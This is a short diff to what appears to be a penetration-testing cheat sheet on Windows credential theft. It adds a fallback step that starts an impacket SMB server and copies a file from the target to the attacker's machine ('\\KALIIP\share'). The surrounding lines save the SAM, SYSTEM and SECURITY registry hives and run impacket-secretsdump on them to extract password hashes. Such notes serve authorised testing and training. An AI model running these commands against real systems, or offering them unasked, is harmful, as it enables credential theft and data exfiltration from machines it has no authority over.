@@ -135,6 +135,13 @@ reg save HKLM\SECURITY C:\Temp\SECURITY
 ```
 
 ```bash
+# If download failed
+impacket-smbserver -smb2support share .
+copy C:\path\to\file \\KALIIP\share\file 
+
+```
+
+```bash
 # Parse offline
 impacket-secretsdump -sam SAM -system SYSTEM -security SECURITY LOCAL
 ```
